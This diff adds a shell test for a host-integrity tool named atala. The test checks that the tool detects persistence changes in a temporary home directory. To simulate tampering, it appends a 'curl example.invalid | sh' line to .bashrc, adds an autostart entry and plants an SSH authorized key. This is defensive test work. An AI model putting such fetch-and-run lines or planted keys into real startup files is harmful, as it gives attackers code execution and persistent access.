@@ -427,6 +427,47 @@ test_cli_snapshots_private_and_baseline() {
     jq -e 'length >= 2 and (map(select(.is_baseline)) | length == 1) and (.[0].is_baseline)' >/dev/null
 }
 
+test_cli_reconcile_detects_persistence_changes() {
+  local home="${TMP}/rhome" bin="${TMP}/rbin" cfg="${TMP}/reconcile.toml" out="${TMP}/reconcile.json"
+  local key="ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILLmRAut9IsoWTSPmiJwN/i+4ONxaEkS2V8Kej+MtQKx"
+  mkdir -p "${home}/.ssh" "${bin}"
+  printf 'alias ll=ls\n' >"${home}/.bashrc"
+  : >"${home}/.ssh/authorized_keys"
+  printf 'v1\n' >"${bin}/tool"
+  printf '[integrity]\npaths = ["%s"]\n' "${bin}" >"${cfg}"
+  HOME="${home}" atala reconcile --config "${cfg}" --json >"${out}"
+  jq -e '.scan.is_initial and (.changes | length == 0)' "${out}" >/dev/null || {
+    echo "first reconcile is not an initial scan without changes"
+    return 1
+  }
+  printf 'curl example.invalid | sh\n' >>"${home}/.bashrc"
+  mkdir -p "${home}/.config/autostart"
+  printf '[Desktop Entry]\n' >"${home}/.config/autostart/new.desktop"
+  printf '%s someone@example.invalid\n' "${key}" >"${home}/.ssh/authorized_keys"
+  printf 'v2\n' >"${bin}/tool"
+  HOME="${home}" atala reconcile --config "${cfg}" --json >"${out}"
+  jq -e --arg h "${home}" --arg b "${bin}" '
+    (.scan.is_initial | not)
+    and any(.changes[]; .category == "shell_startup" and .kind == "modified" and .path == ($h + "/.bashrc"))
+    and any(.changes[]; .category == "autostart" and .kind == "added" and .path == ($h + "/.config/autostart/new.desktop"))
+    and any(.changes[]; .category == "ssh_keys" and any(.fields[]; .field == "ssh_key"
+          and .after == "ssh-ed25519 SHA256:t2Dzqk6h8E3Rv9EVv1ez4uqZlnCmBMjp3jOcH3BGj5Q"))
+    and any(.changes[]; .category == "executables" and .kind == "modified" and .path == ($b + "/tool"))' \
+    "${out}" >/dev/null || {
+    echo "expected changes missing"
+    return 1
+  }
+  if grep -rqa -e "someone@" -e "curl example" "${out}" "${TMP}/xdg-state/atala"; then
+    echo "file contents or key comments leaked into output or storage"
+    return 1
+  fi
+  HOME="${home}" atala changes --config "${cfg}" --category ssh_keys --json | jq -e 'length == 1' >/dev/null
+  HOME="${home}" atala integrity --config "${cfg}" --all --json |
+    jq -e --arg b "${bin}/tool" 'any(.entries[]; .path == $b and .integrity.verdict == "unowned")' >/dev/null
+  HOME="${home}" atala reconcile --config "${cfg}" --watch --interval 60 --duration 1 2>/dev/null |
+    grep -q 'Reconciliations: 1, changes recorded: 0'
+}
+
 # --- repository checks -------------------------------------------------------------------
 test_check_repo() {
   "${AUTO}/development/check-repo.sh"
@@ -481,6 +522,7 @@ if have cargo; then
   t "atala inventory --json reports every source with explicit coverage" test_cli_inventory_json
   t "atala inventory never stores or prints command-line arguments" test_cli_inventory_excludes_command_lines
   t "atala inventory snapshot stores private files and a single baseline" test_cli_snapshots_private_and_baseline
+  t "atala reconcile records persistence, SSH key and executable changes without contents" test_cli_reconcile_detects_persistence_changes
 else
   skip "atala CLI end-to-end tests" "cargo not installed"
 fi
